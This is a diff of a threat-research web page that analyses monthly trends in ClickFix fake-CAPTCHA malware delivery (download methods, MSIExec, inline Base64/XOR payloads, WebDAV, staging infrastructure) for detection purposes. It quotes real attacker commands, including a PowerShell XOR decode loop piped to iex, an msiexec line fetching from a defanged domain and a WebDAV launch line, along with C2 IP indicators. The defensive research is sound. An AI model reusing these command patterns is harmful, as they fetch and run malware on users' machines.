@@ -1,7 +1,7 @@
 ---
 layout: default
-title: "ClickFix Delivery Chain: Trend Analysis"
-description: "ClickFix delivery-chain trends through the Detection Chokepoint Framework. Behavioural classification from Carson ClickFix Hunter (per-domain clipboard commands) with MHaggis ClickGrab crawl volume. Tracks cradle family rotation, encoding obfuscation, and the inline-payload shift, Aug 2025 – May 2026."
+title: "ClickFix delivery and MaaS"
+description: "Changes in ClickFix delivery, source-reported endpoint cases and the evidence needed to trace the handoff."
 permalink: /trends/clickgrab/
 ---
 
@@ -85,70 +85,6 @@ permalink: /trends/clickgrab/
 }
 .cg-rec-examples-toggle:hover { color: var(--text-muted); }
 
-/* ── Sidebar + layout (local override to survive Tailwind preflight) ── */
-.trends-layout {
-  display: flex;
-  gap: 2rem;
-  max-width: 1100px;
-  margin: 0 auto;
-  padding: 2rem 1.5rem 4rem;
-}
-.trends-sidebar {
-  width: 160px;
-  flex-shrink: 0;
-  position: sticky;
-  top: 5rem;
-  align-self: flex-start;
-  height: fit-content;
-  padding: 1rem 0;
-}
-.trends-sidebar ul { list-style: none; padding: 0; margin: 0; }
-.trends-sidebar li { margin: 0; }
-.trends-sidebar a {
-  display: block;
-  font-family: var(--font-mono, ui-monospace, monospace);
-  font-size: .73rem;
-  color: var(--text-dim, #484f58);
-  padding: .35rem .75rem;
-  text-decoration: none;
-  border-left: 2px solid transparent;
-  border-radius: 0 3px 3px 0;
-  transition: color .15s, border-color .15s, background .15s;
-}
-.trends-sidebar a:hover {
-  color: var(--text-muted);
-  text-decoration: none;
-  background: rgba(255,255,255,0.025);
-}
-.trends-sidebar a.active {
-  color: var(--text, #c9d1d9);
-  font-weight: 500;
-  border-left: 3px solid var(--accent, #f0883e);
-  box-shadow: inset 3px 0 8px -4px rgba(240,136,62,0.4);
-  background: rgba(240,136,62,0.07);
-}
-.trends-content {
-  flex: 1;
-  min-width: 0;
-}
-
-@media (max-width: 900px) {
-  .trends-layout { flex-direction: column; padding: 2rem 1rem 4rem; }
-  .trends-sidebar {
-    position: fixed; bottom: 0; left: 0; right: 0;
-    width: 100%; top: auto; align-self: auto;
-    background: rgba(13,17,23,0.92); backdrop-filter: blur(8px);
-    border-top: 1px solid var(--border); padding: .5rem 0; z-index: 100;
-  }
-  .trends-sidebar ul { display: flex; gap: 0; justify-content: space-around; width: 100%; }
-  .trends-sidebar a {
-    border-left: none; border-bottom: 2px solid transparent;
-    padding: .3rem .5rem; font-size: .6rem; text-align: center;
-  }
-  .trends-sidebar a.active { border-bottom-color: var(--accent); border-left-color: transparent; }
-  .trends-content { padding-bottom: 3.5rem; }
-}
-
 /* ── Detection rec cards (matches edge exploits page) ── */
 .det-rec {
   background: var(--bg-card); border: 1px solid var(--border);
@@ -182,208 +118,60 @@ details[open] > summary { margin-bottom: 0.4rem; }
 .tier-na { background: rgba(107,114,128,0.15); color: var(--text-muted); }
 </style>
 
-<div class="trends-layout">
-<nav class="trends-sidebar" id="trends-nav">
-  <ul>
-    <li><a href="#research-brief">Research at a glance</a></li>
-    <li><a href="#case-comparison">Case comparison</a></li>
-    <li><a href="#downstream-tradecraft">Downstream tradecraft</a></li>
-    <li><a href="#detection-artifacts">Detection artifacts</a></li>
+<link rel="stylesheet" href="{{ '/assets/css/trend-study.css' | relative_url }}">
+<script type="module" src="{{ '/assets/js/trend-study.mjs' | relative_url }}"></script>
+<noscript><style>.study-chart .cg-chart-wrap, .study-chart-hint { display:none; } .study-article .cg-infra-detail-row { display:table-row; }</style></noscript>
+{% assign archive = site.data.clickgrab_trends %}
+{% assign monthly = archive.domain_monthly %}
+{% assign may = monthly | where: 'month', '2026-05' | first %}
+{% assign nov = monthly | where: 'month', '2025-11' | first %}
+{% assign june = monthly | where: 'month', '2026-06' | first %}
+{% assign july = monthly | where: 'month', '2026-07' | first %}
 
-    <li><a href="#overview" class="active">Overview</a></li>
-    <li><a href="#framework">Framework</a></li>
-    <li><a href="#volume">Volume</a></li>
-    <li><a href="#cradles">Cradles</a></li>
-    <li><a href="#evasion">Evasion</a></li>
-    <li><a href="#msiexec">MSIExec</a></li>
-    <li><a href="#inline">Inline</a></li>
-    <li><a href="#staging">Staging</a></li>
-    <li><a href="#recommendations">Detections</a></li>
-  </ul>
-</nav>
-<div class="cg-page trends-content" id="overview">
+<div class="study-layout">
+  <header class="study-opening" id="overview">
+    <nav class="study-breadcrumb" aria-label="Breadcrumb">
+      <a href="{{ '/trends/' | relative_url }}">Trends</a><span aria-hidden="true">/</span><span>Delivery research</span>
+    </nav>
+    <h1>ClickFix delivery and MaaS</h1>
+    <div class="study-opening-grid" id="research-brief">
+      <div>
+        <p class="study-deck" data-research-question="findings">ClickFix delivery shifted from download-heavy commands to more inline text, then back toward remote methods in a partial July window. The same kind of lure can lead to different endpoint behavior.</p>
+        <p class="study-decision"><strong>Defensive implication.</strong> Trace the handoff into the user’s interpreter. Use installer or runtime evidence to confirm what followed. A lure visit and a command with no URL leave later activity unresolved.</p>
+        <p class="study-decision"><a href="#delivery-evolution">See how delivery changed</a> · <a href="#case-comparison">Compare the endpoint cases</a></p>
+      </div>
+      <dl class="study-scope">
+        <div><dt>Classified commands</dt><dd>ClickFix Hunter · August 2025 to July 2026. July is partial.</dd></div>
+        <div><dt>Crawl observations</dt><dd>ClickGrab · {{ archive.meta.date_range | escape }}.</dd></div>
+        <div><dt>Incident reports</dt><dd>eSentire · ErrTraffic published August 2026 and ROMULUS observed November 2026.</dd></div>
+      </dl>
+    </div>
+  </header>
 
-<h1>ClickFix Delivery Chain: Trend Analysis</h1>
-<p class="cg-meta">
-  Data: <a href="https://github.com/mhaggis/ClickGrab" target="_blank" rel="noopener">MHaggis ClickGrab</a> + <a href="https://clickfix.carsonww.com/" target="_blank" rel="noopener">ClickFix Hunter</a>
-  &nbsp;·&nbsp; Period: Aug 2025 – May 2026
-  &nbsp;·&nbsp; {{ site.data.clickgrab_trends.meta.total_reports }} nightly reports + {{ site.data.clickgrab_trends.meta.total_domains }} domains
-  &nbsp;·&nbsp; Generated: {{ site.data.clickgrab_trends.meta.generated }}
-</p>
+  <nav class="study-nav" id="trends-nav" aria-label="In this study" data-study-nav>
+    <details>
+      <summary>In this study</summary>
+      <ol>
+        <li><a href="#distribution">Distribution</a></li>
+        <li><a href="#delivery-evolution">Delivery evolution</a></li>
+        <li><a href="#reported-cases">Reported cases</a></li>
+        <li><a href="#framework">Windows boundaries</a></li>
+        <li><a href="#defensive-strategy">Defensive strategy</a></li>
+        <li><a href="#evidence-sources">Evidence and sources</a></li>
+      </ol>
+    </details>
+  </nav>
 
-<!-- ── Dataset Overview ──────────────────────────────────────────────── -->
-<!-- Behavioural cards use the CLEAN per-domain command classification (Carson ClickFix
-     Hunter); only "Sites crawled" is MHaggis site-crawl volume. See DECISIONS #012. -->
-<div class="cg-stats">
-  <div class="cg-stat">
-    <div class="cg-stat-val">{{ site.data.clickgrab_trends.meta.total_domains }}</div>
-    <div class="cg-stat-lbl">ClickFix domains</div>
-  </div>
-  <div class="cg-stat">
-    <div class="cg-stat-val">{{ site.data.clickgrab_trends.meta.total_sites_crawled | divided_by: 1000 }}k+</div>
-    <div class="cg-stat-lbl">Sites crawled</div>
-  </div>
-  <div class="cg-stat">
-    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_cradles_total.msiexec }}</div>
-    <div class="cg-stat-lbl">MSIExec deliveries</div>
-  </div>
-  <div class="cg-stat">
-    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_evasion_totals.no_url }}</div>
-    <div class="cg-stat-lbl">Inline payloads (no URL)</div>
-  </div>
-  <div class="cg-stat">
-    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_evasion_totals.base64 }}</div>
-    <div class="cg-stat-lbl">Base64 encoded</div>
-  </div>
-  <div class="cg-stat">
-    <div class="cg-stat-val">{{ site.data.clickgrab_trends.domain_evasion_totals.hex_xor }}</div>
-    <div class="cg-stat-lbl">Hex-XOR payloads</div>
-  </div>
-</div>
-
-<!-- ── Framework Chain Map ───────────────────────────────────────────── -->
-{% include trend-investigation.html study="clickfix" guidance="recommendations" %}
-
-<section class="trend-route-framework" aria-labelledby="framework">
-<h2 id="framework">Detection Chokepoint Framework</h2>
-<p>The Windows route modeled here begins when a user submits attacker-supplied input. The launch surface can start an interpreter with that input, or an open terminal can pass it to the existing interpreter. To reach the modeled objective, the interpreter must evaluate the input in that session. The cards show observation points reported across different cases.</p>
-
-<div class="cg-chain" role="list" aria-label="ClickFix observation points">
-  <div class="cg-chain-stage cg-chain-stage--blind" role="listitem">
-    <span class="cg-chain-label">Lure exposure</span>
-    <span class="cg-chain-sub">Fake CAPTCHA / reCAPTCHA page</span>
-    <span class="cg-tier-badge cg-tier-blind">LURE DELIVERY</span>
-  </div>
-  <div class="cg-chain-stage cg-chain-stage--blind" role="listitem">
-    <span class="cg-chain-label">JS → clipboard</span>
-    <span class="cg-chain-sub">Clipboard content on some lure paths</span>
-    <span class="cg-tier-badge cg-tier-blind">CLIPBOARD WRITE</span>
-  </div>
-  <div class="cg-chain-stage cg-chain-stage--t1" role="listitem">
-    <span class="cg-chain-label">Process spawn</span>
-    <span class="cg-chain-sub">New interpreter route</span>
-    <span class="cg-tier-badge cg-tier-t1">PROCESS START</span>
-  </div>
-  <div class="cg-chain-stage cg-chain-stage--t1" role="listitem">
-    <span class="cg-chain-label">Network fetch</span>
-    <span class="cg-chain-sub">IWR / IRM / WebClient / Curl</span>
-    <span class="cg-tier-badge cg-tier-t1">T1105 INGRESS TOOL</span>
-  </div>
-  <div class="cg-chain-stage cg-chain-stage--t2" role="listitem">
-    <span class="cg-chain-label">Payload write</span>
-    <span class="cg-chain-sub">File-backed delivery routes</span>
-    <span class="cg-tier-badge cg-tier-t2">FILE TELEMETRY</span>
-  </div>
-  <div class="cg-chain-stage cg-chain-stage--t3" role="listitem">
-    <span class="cg-chain-label">Cleanup</span>
-    <span class="cg-chain-sub">File deletion on some execution paths</span>
-    <span class="cg-tier-badge cg-tier-t3">T1070 CLEANUP</span>
-  </div>
-</div>
-
-<p>A lure visit or clipboard write provides delivery context. Look for a process start on the new-interpreter route and attributed input or runtime activity on the existing-interpreter route. Inline payloads can skip the fetch, and file writes or cleanup depend on what runs later. Fetch and file records can corroborate those steps. To tie evaluation back to a lure, correlate the user session, input and interpreter activity. See the <a href="{{ '/chokepoints/clickfix-techniques/' | relative_url }}">ClickFix Techniques chokepoint page</a> for the scoped routes and telemetry.</p>
-
-</section>
-
-<!-- ── Chart A: Monthly Volume ───────────────────────────────────────── -->
-<h2 id="volume">Monthly Volume: Malicious Domain Count</h2>
-<p>Unique malicious ClickFix domains observed per month from the domain dataset. Volume spikes correlate with specific campaigns. The Nov 2025 surge was driven by the <code>shift-art[.]com</code> MSIExec campaign (669 domains).</p>
-
-<div class="cg-chart-wrap">
-  <div class="cg-chart-title">Malicious ClickFix domains by month</div>
-  <div id="cg-chart-volume"></div>
-</div>
-
-<div class="cg-callout cg-callout--alert">
-  <strong>May 2026: 92.4% of domains now carry inline payloads.</strong> Up from 65% in April and 40% in March, the no-URL rate has hit a new high. Base64 accounts for 67% of May domains (354/528). A new delivery variant also appeared: <code>conhost --headless cmd /c "pushd \\IP@port\DavWWWRoot &amp;&amp; start GoogleUpdate"</code> mounts a WebDAV share and launches a binary impersonating Google Update - no PowerShell, no HTTP fetch, no URL in the clipboard command at all. An HTTP download selector would miss this WebDAV handoff. Investigate the reported <code>conhost.exe</code> or <code>cmd.exe</code> launch and UNC path with endpoint and network records.
-</div>
-
-<!-- ── Chart B: Cradle Family Evolution ──────────────────────────────── -->
-<h2 id="cradles">T1105 Ingress Tool Transfer: Cradle Family Evolution</h2>
-<p>The remote-download branch requires a fetch. This chart shows changes in the download method found in archived commands. Endpoint and network records would be needed to measure execution or detection coverage.</p>
-
-<div class="cg-chart-wrap">
-  <div class="cg-chart-title">Monthly cradle family distribution (PowerShell download method)</div>
-  <div id="cg-chart-cradles"></div>
-</div>
-
-<div class="cg-callout cg-callout--warn">
-  <strong>December 2025: WebClient and Curl increased as IWR/IEX declined.</strong> A selector limited to <code>iwr|Invoke-WebRequest</code> would miss those strings. The December distribution shows a change in observed methods. The cause of the shift remains unknown.
-</div>
-
-<div class="cg-callout cg-callout--alert">
-  <strong>Mar 2026: IWR came back.</strong> After nearly disappearing in Dec–Jan, IWR surged to 27.7% in March. A <code>verifyhumanbot[.]com</code> / <code>SafeAntiBotsNet</code> campaign brought it right back. The return illustrates why it is worth keeping method-specific and behavior-based hypotheses under review. A candidate that correlates an unusual PowerShell launch with process-attributed egress could apply across multiple download methods. Confirm the process relationship and network fields on representative endpoint events.
-</div>
-
-<div class="cg-callout cg-callout--info">
-  <strong>Process-attributed egress is a shared observation point on the reported HTTP download routes.</strong> IWR → WebClient → Curl → IWR again. The download method rotated three times in six months. On a route that launches PowerShell, investigate the initiating user session, process lineage and outbound connection together. The archive alone does not establish those endpoint events.
-</div>
-
-<div class="cg-callout cg-callout--alert">
-  <strong>Summer 2026: rotation back to remote fetch.</strong> After the spring pivot to inline encoded payloads (April-May ran 65-92% no-remote-fetch), delivery swung back to download cradles. IWR climbed to 28% of June domains and 36% of July, WebClient to 15% then 24%, curl to 33% in July, while inline payloads dropped to 12%. Meanwhile msiexec, the late-2025 story, is finished: a brief 14% April blip, then 1% or less every month after, 0% in July. The crawl shows familiar delivery branches returning. Endpoint records would be needed to measure execution or detector coverage. (July is a partial month, exported mid-month, so treat its shares as directional.)
-</div>
-
-<!-- ── Chart C: Evasion Technique Trends ─────────────────────────────── -->
-<h2 id="evasion">Evasion Technique Trends: Where Adversaries Are Adapting</h2>
-<p>The chart counts evasion techniques observed at sites in the collection. Sustained changes and short spikes help prioritize review. The counts leave campaign intent and the effect of defensive controls unresolved.</p>
-
-<div class="cg-chart-wrap">
-  <div class="cg-chart-title">Monthly evasion technique prevalence (count of sites using each technique)</div>
-  <div id="cg-chart-evasion"></div>
-</div>
-
-<div class="cg-callout cg-callout--warn">
-  <strong>Self-delete was a burst, not a trend.</strong> 27.4% in Dec → 2.3% Jan → 0% by April. One campaign tried it, others didn't pick it up. It's in the toolkit but it's not the future. If you built file-write-then-delete correlation rules in December, keep them, but the bigger threat is below.
-</div>
-
-<div class="cg-callout cg-callout--warn">
-  <strong>The spring inline-encoding wave passed.</strong> Base64 spiked to <strong>67%</strong> of May domains (354/528), almost entirely one token (<code>frombase64string</code>, 352 of 354), then collapsed to near-zero (0% June, 1% July). It barely overlapped hex-XOR (2 of May's 354 base64 domains also used <code>-bxor</code>), so it reads as a single campaign cluster passing through, not a re-tooling. Hex-XOR ran its own arc, heavy through April and May (<strong>54% of April domains</strong> at 97/181, still 116 sites in May) before falling off through the summer: 16% June, 0% July. Neither inline encoder stuck. By July inline encoding is essentially gone and delivery has swung back to plaintext remote cradles (see the cradle chart above). The lesson holds either way: detect the encoding act, not the encoder. <code>[Convert]::FromBase64String</code> piped to <code>iex</code>, the <code>-bxor</code> decode loop, or <code>-enc</code> from an unusual parent. The content is opaque; the execution context isn't.
-</div>
-
-<div class="cg-callout cg-callout--warn">
-  <strong>Mixed-case is dead.</strong> POWerShEll, PowErsHeLL: peaked mid-2025, trending to zero. Base64 replaced it as the primary obfuscation. Keep case-insensitive matching where appropriate. The chart measures observed command patterns.
-</div>
-
-<!-- ── MSIExec Delivery ─────────────────────────────────────────── -->
-<h2 id="msiexec">New Cradle Family: MSIExec Package Installation</h2>
-<p>In November 2025, the ClickFix chokepoint shifted underneath the detection layer. 87% of domains rotated from PowerShell cradles to <code>msiexec /i</code>. MSIExec delivery peaked at 669/767 domains before declining through Q1 2026. The shift changed which endpoint behavior an analyst would look for. A selector limited to PowerShell would leave the modeled MSIExec route uncovered. The crawl did not measure detector performance.</p>
-
-<p>The <code>shift-art[.]com</code> campaign drove the surge: 651 domains using fake Cloudflare verification paths. The URL structure alone is worth a detection:</p>
-
-<pre class="logic-block rounded-lg p-4 overflow-x-auto text-[.8rem]"><code>msiexec /i hxxps[://]shift-art[.]com/123/cloudflare/verify/humanverfification/cloudflarechallenge/CustomerID37832738/</code></pre>
-
-<div class="cg-callout cg-callout--alert">
-  <strong>Inspect the launch and the fetch separately.</strong> On the reported MSIExec route, investigate the initiating user session, the installer process and the package source. Use process lineage when present. A package fetch alone leaves installer execution and later effects unresolved. Oct 18% → <strong>Nov 87%</strong> → Dec 34% → Jan 24% → Feb 29% → Mar 2% → Apr 14% → 1% or less May through July (0% in July).
-</div>
-
-<h3>WScript/VBS: A Failed Diversification (Dec 2025 – Feb 2026)</h3>
-<p>Adversaries also tried VBS in the same diversification window. Dec 2025 (21.9%), peaked Jan (46.3%), dead by March (0%). Used <code>CreateObject("WinHttp.WinHttpRequest.5.1")</code> to fetch payloads via WScript. Its share in this archive declined while WebClient and Curl continued to appear. The cause and the effect of EDR coverage are unverified.</p>
-
-<!-- ── Inline Payloads ─────────────────────────────────────────── -->
-<h2 id="inline">Strategic Shift: Inline Payloads Bypassing Network Fetch Detection</h2>
-<p>Here's the finding that changes the detection calculus: <strong>92% of May 2026 domains have no URL in the clipboard command at all.</strong> Up from 28% in August. The archive records the submitted text. An inline route can evaluate input without fetching a separate payload. The absence of a URL in that text leaves later network activity unresolved.</p>
-
-<p>Base64 accounted for 67% of May domains (354/528), but that was a single-campaign spike (see above) - by June it collapsed to near-zero while <strong>hex XOR</strong> (<code>$k/$d</code> variable patterns with <code>-bxor</code> decoding, 65 instances in March) held around 16% before fading to zero by July. A newer <strong>WebDAV delivery</strong> variant also appears, using <code>conhost --headless cmd /c "pushd \\IP@port\DavWWWRoot &amp;&amp; start GoogleUpdate"</code> - no PowerShell, no HTTP, nothing to intercept at the network layer. The social engineering does double duty. Fake CAPTCHA comments inside the payload reinforce the lure:</p>
-
-<pre class="logic-block rounded-lg p-4 overflow-x-auto text-[.8rem]"><code>powershell -w hidden &lt;# I am not a robot - Cloudflare ID: 8e3f2a #&gt; $k='xK9mP2';$d='4a5b6c...';
-$b=[byte[]]@();for($i=0;$i-lt$d.Length;$i+=2){$b+=[byte]("0x"+$d.Substring($i,2))-bxor[byte]$k[$i%$k.Length]};
-iex([Text.Encoding]::UTF8.GetString($b))</code></pre>
-
-<div class="cg-callout cg-callout--alert">
-  <strong>92% of May 2026 domains had no URL in the clipboard command.</strong> That share describes archive content. For inline execution, consider a separate decode-and-execute signal: unusual parent → PowerShell with <code>-enc</code>, <code>-bxor</code> operations, or <code>[Convert]::FromBase64String</code> piped to <code>iex</code>. Evaluate both candidates against their scoped routes. The WebDAV report also motivates separate correlation of process and UNC path evidence.
-</div>
-
-<p>Monthly no-URL trend: Aug 28% → Sep 29% → Oct 32% → Nov 5% → Dec 7% → Jan 16% → Feb 6% → Mar 40% → Apr 65% → May 92% → <strong>Jun 88%</strong>.</p>
-
-<h3>Port 5506 C2 Infrastructure Cluster</h3>
-<p>333 domains call back to port 5506 across 14 IPs in a few /24 ranges. One operator, one port, zero legitimate services using 5506. This is the kind of infrastructure fingerprint that makes network detection easy.</p>
-
-<div class="cg-callout cg-callout--info">
-  <strong>Any outbound connection to port 5506 from a workstation is suspicious.</strong> Port 5506 is not used by any common legitimate service. Top nodes: <code>198[.]13[.]158[.]127:5506</code> (186 domains), <code>178[.]17[.]59[.]40:5506</code> (64), <code>78[.]40[.]209[.]164:5506</code> (40).
-</div>
-
-<!-- ── Staging Infrastructure ────────────────────────────────────────── -->
-<h2 id="staging">Staging Infrastructure</h2>
+  <article class="cg-page study-article" aria-label="ClickFix research">
+    <section class="study-chapter" id="distribution" aria-labelledby="distribution-title">
+      <h2 id="distribution-title">Distribution and delivery infrastructure</h2>
+      <p class="study-lead">Which evidence follows the delivery service, and which evidence follows an affected endpoint?</p>
+      <p class="study-prose" data-research-question="delivery">In a malware-as-a-service ecosystem, a distribution service can supply the lure or help get it in front of users. The later installer, script and runtime behavior can vary by case. Shared branding, hosting or a delivery method gives investigators a lead. The reviewed sources leave shared ownership and campaign lineage unresolved.</p>
+      <h3 id="staging">Where archived commands point</h3>
+      <p class="study-prose">ClickGrab records staging references, including shared CDN and managed-hosting services. Check the requested path and correlate it with the originating process before treating the infrastructure as evidence of execution.</p>
+      <details class="study-disclosure" data-preview-omit="archive">
+  <summary>Historical staging observations and infrastructure table</summary>
+  <div class="study-disclosure-body">
 <p>Where the payloads actually live. CDN-hosted staging defeats domain-reputation blocking because the infrastructure <em>is</em> legitimate web hosting. You can't blocklist <code>raw.githubusercontent.com</code> without breaking your developers' workflows. Detection has to be contextual. A network appliance fetching a shell script from GitHub and piping it to bash is anomalous regardless of the domain.</p>
 
 <div style="overflow-x:auto;">
@@ -418,8 +206,8 @@ iex([Text.Encoding]::UTF8.GetString($b))</code></pre>
         {% else %}-{% endif %}
       </td>
       <td style="color:var(--text-muted);font-family:inherit;font-size:.8rem;">
-        {% if d.cdn %}Domain reputation blocklists ineffective (legitimate CDN provider)
-        {% elsif d.hosting_type == "bulletproof" %}Abuse-tolerant VPS - takedown requests ignored; block by ASN or IP range
+        {% if d.cdn %}Shared CDN. Review the requested path and process context before blocking a provider domain.
+        {% elsif d.hosting_type == "bulletproof" %}Hosting classification from the archive. Review individual infrastructure before applying an ASN-wide block.
         {% elsif d.hosting_type == "compromised" %}Legitimate site used as payload host - blocking harms the victim domain
         {% elsif d.domain contains "wpengine.com" %}Managed WP hosting - blocklist removes legitimate sites
         {% elsif d.domain contains "blogspot.com" or d.domain contains "blogger.com" %}Google-hosted; domain blocking would block all of Blogger
@@ -488,11 +276,209 @@ iex([Text.Encoding]::UTF8.GetString($b))</code></pre>
 <p style="font-size:.75rem;color:var(--text-dim);margin:.25rem 0 .75rem;">Domain names and observation counts are from ClickGrab nightly reports. Hosting type is only classified when verifiable from the domain itself (e.g., <code>*.cdn-website.com</code> = CDN, <code>*.wpengine.com</code> = managed hosting). IP enrichment (ASN, geo, registrar) requires running the enrichment pipeline. Unverified entries show "Unknown."</p>
 
 <div class="cg-callout cg-callout--alert">
-  <strong>CDN-hosted staging defeats domain blocking.</strong> <code>irp.cdn-website.com</code> appeared in {{ site.data.clickgrab_trends.staging_domains.first.count }} payload fetches. This is a legitimate CDN used by website builders. Blocking it would impact legitimate sites. Detection must shift to behavioral signals (PowerShell → network → unusual domain path) rather than domain-reputation lookup.
+  <strong>CDN-hosted staging complicates domain blocking.</strong> <code>irp.cdn-website.com</code> appeared in {{ site.data.clickgrab_trends.staging_domains.first.count }} payload fetches. This is a legitimate CDN used by website builders. Blocking it would impact legitimate sites. Investigate the process-attributed connection and requested path where those records are available. Domain reputation alone leaves the request’s purpose unresolved.
+</div>
+  </div>
+</details>
+    </section>
+
+    <section class="study-chapter" id="delivery-evolution" aria-labelledby="delivery-title">
+      <h2 id="delivery-title">How delivery changed</h2>
+      <p class="study-lead">In November 2025, the archive classified {{ nov.msiexec }} of {{ nov.n }} domains under MSIExec. In May 2026, {{ may.no_url }} of {{ may.n }} classified domains had no URL in the captured command. Several remote methods increased in June and appeared again in July’s partial export.</p>
+      <p class="study-caveat">The classifications describe archived command text. The absence of a URL leaves later file access, network activity and execution unresolved.</p>
+      <p class="study-chart-hint">Scroll charts horizontally or open the values tables.</p>
+      <h3 id="volume">How many domains were classified each month?</h3>
+      <figure class="study-chart">
+<div class="cg-chart-wrap" tabindex="0" role="region" aria-labelledby="volume">
+  <div class="cg-chart-title">Classified ClickFix domains per month</div>
+  <div id="cg-chart-volume"></div>
+</div>
+  <figcaption>ClickFix Hunter per-domain command export. Counts are classified domains per month, August 2025 to July 2026. July is partial.</figcaption>
+  {% include trend-monthly-values.html rows=monthly partial_month="2026-07" label="Monthly classified domain counts" columns="n:Classified domains" %}
+</figure><details class="study-disclosure" data-preview-omit="archive">
+  <summary>Volume observations and the November campaign</summary>
+  <div class="study-disclosure-body">
+<p>Unique malicious ClickFix domains observed per month from the domain dataset. Volume spikes correlate with specific campaigns. The Nov 2025 surge was driven by the <code>shift-art[.]com</code> MSIExec campaign (669 domains).</p>
+
+
+
+<div class="cg-callout cg-callout--alert">
+  <strong>May 2026: 488 of 528 classified domains had no URL in the captured command.</strong> Up from 65% in April and 40% in March, the no-URL rate has hit a new high. Base64 accounts for 67% of May domains (354/528). The archive also contains this WebDAV-related command: <code>conhost --headless cmd /c "pushd \\IP@port\DavWWWRoot &amp;&amp; start GoogleUpdate"</code> refers to a WebDAV share and a binary presented as Google Update. The command contains no literal URL. Seeing it in the archive leaves the share access and executable start unresolved. Investigate the reported <code>conhost.exe</code> or <code>cmd.exe</code> launch and UNC path with endpoint and network records.
+</div>
+  </div>
+</details>
+      <h3 id="cradles">How did delivery-method counts change?</h3>
+      <figure class="study-chart">
+<div class="cg-chart-wrap" tabindex="0" role="region" aria-labelledby="cradles">
+  <div class="cg-chart-title">Monthly counts for six delivery methods</div>
+  <div id="cg-chart-cradles"></div>
+</div>
+  <figcaption>Method counts in the same monthly archive. Compare each method with its monthly population. The archive leaves the cause of a change and detector coverage unresolved.</figcaption>
+  {% include trend-monthly-values.html rows=monthly partial_month="2026-07" label="Monthly delivery-method counts" columns="n:Total|iwr:IWR|irm:IRM|webclient:WebClient|curl:Curl|msiexec:MSIExec|mshta:MSHTA|vbs:VBS" %}
+</figure><details class="study-disclosure" data-preview-omit="archive">
+  <summary>December, March and summer observations</summary>
+  <div class="study-disclosure-body">
+<p>The remote-download branch requires a fetch. This chart shows changes in the download method found in archived commands. Endpoint and network records would be needed to measure execution or detection coverage.</p>
+
+
+
+<div class="cg-callout cg-callout--warn">
+  <strong>December 2025: WebClient and Curl increased as IWR/IEX declined.</strong> A selector limited to <code>iwr|Invoke-WebRequest</code> would miss those strings. The December distribution shows a change in observed methods. The cause of the shift remains unknown.
 </div>
 
-<!-- ── Detection Recommendations ────────────────────────────────────── -->
-<h2 id="recommendations">Detection Recommendations</h2>
+<div class="cg-callout cg-callout--alert">
+  <strong>Mar 2026: IWR came back.</strong> In March, the classified export recorded IWR on 65 of 410 domains. Historical reporting includes the <code>verifyhumanbot[.]com</code> / <code>SafeAntiBotsNet</code> activity. The monthly count alone leaves campaign attribution unresolved. The return illustrates why it is worth keeping method-specific and behavior-based hypotheses under review. A candidate that correlates an unusual PowerShell launch with process-attributed egress could apply across multiple download methods. Confirm the process relationship and network fields on representative endpoint events.
+</div>
+
+<div class="cg-callout cg-callout--info">
+  <strong>Process-attributed egress is a shared observation point on the reported HTTP download routes.</strong> IWR → WebClient → Curl → IWR again. The download method rotated three times in six months. On a route that launches PowerShell, investigate the initiating user session, process lineage and outbound connection together. The archive alone does not establish those endpoint events.
+</div>
+
+<div class="cg-callout cg-callout--alert">
+  <strong>Summer 2026: rotation back to remote fetch.</strong> About 65% of April and 92% of May classified domains had no URL in the captured text. IWR reached 28% of June domains and 36% of partial July, WebClient reached 15% and 24%, and Curl reached 33% in partial July. No-URL text made up 13 of 106 partial-July domains. MSIExec declined from 25 of 181 April domains to five of 424 in June and zero in partial July. Endpoint records would be needed to measure execution or detector coverage. (July is a partial month, exported mid-month, so treat its shares as directional.)
+</div>
+  </div>
+</details>
+      <h3 id="evasion">What changed in the captured text?</h3>
+      <figure class="study-chart">
+<div class="cg-chart-wrap" tabindex="0" role="region" aria-labelledby="evasion">
+  <div class="cg-chart-title">Monthly counts for three command features</div>
+  <div id="cg-chart-evasion"></div>
+</div>
+  <figcaption>Command-feature counts in the same monthly archive. Features can overlap. Endpoint records are required to confirm execution or later network activity.</figcaption>
+  {% include trend-monthly-values.html rows=monthly partial_month="2026-07" label="Monthly command-feature counts" columns="n:Total|no_url:No URL|base64:Base64|hex_xor:Hex-XOR" %}
+</figure><details class="study-disclosure" data-preview-omit="archive">
+  <summary>Historical command-pattern observations</summary>
+  <div class="study-disclosure-body">
+<p>The chart counts evasion techniques observed at sites in the collection. Sustained changes and short spikes help prioritize review. The counts leave campaign intent and the effect of defensive controls unresolved.</p>
+
+
+
+<div class="cg-callout cg-callout--warn">
+  <strong>Self-delete peaked in the winter archive.</strong> The historical observation series recorded 27.4% in December, 2.3% in January and zero by April. Collection coverage limits any conclusion about adoption outside that series. Assess file-write, execution and deletion correlation on local endpoint data.
+</div>
+
+<div class="cg-callout cg-callout--warn">
+  <strong>The spring inline-encoding wave passed.</strong> Base64 spiked to <strong>67%</strong> of May domains (354/528), almost entirely one token (<code>frombase64string</code>, 352 of 354), then collapsed to near-zero (0% June, 1% July). It barely overlapped hex-XOR (2 of May's 354 base64 domains also used <code>-bxor</code>), which shows limited overlap between those two features in the May archive. Hex-XOR ran its own arc, heavy through April and May (<strong>54% of April domains</strong> at 97/181, still 116 sites in May) before falling off through the summer: 16% June, 0% July. Both features declined in the July snapshot while several remote methods increased. Investigate observable decode-and-execute behavior where the endpoint records show it. <code>[Convert]::FromBase64String</code> piped to <code>iex</code>, the <code>-bxor</code> decode loop, or <code>-enc</code> from an unusual parent. Process and script records can add execution context when collected.
+</div>
+
+<div class="cg-callout cg-callout--warn">
+  <strong>Mixed-case text declined in the archive.</strong> POWerShEll and PowErsHeLL were most common in the mid-2025 observations. Base64 rose in a later collection window. The series leaves a causal relationship unresolved. Keep case-insensitive matching where appropriate. The chart measures observed command patterns.
+</div>
+  </div>
+</details>
+      <h3 id="msiexec">MSIExec delivery in the archive</h3>
+      <details class="study-disclosure" data-preview-omit="archive">
+  <summary>Campaign counts and Windows Installer context</summary>
+  <div class="study-disclosure-body">
+<p>In November 2025, the archive associated 669 of 767 classified domains with <code>msiexec /i</code>. Its share fell to 2% by March 2026 after remaining elevated earlier in the quarter. The dataset records monthly cohorts. The shift changed which endpoint behavior an analyst would look for. A selector limited to PowerShell would leave the modeled MSIExec route uncovered. The crawl did not measure detector performance.</p>
+
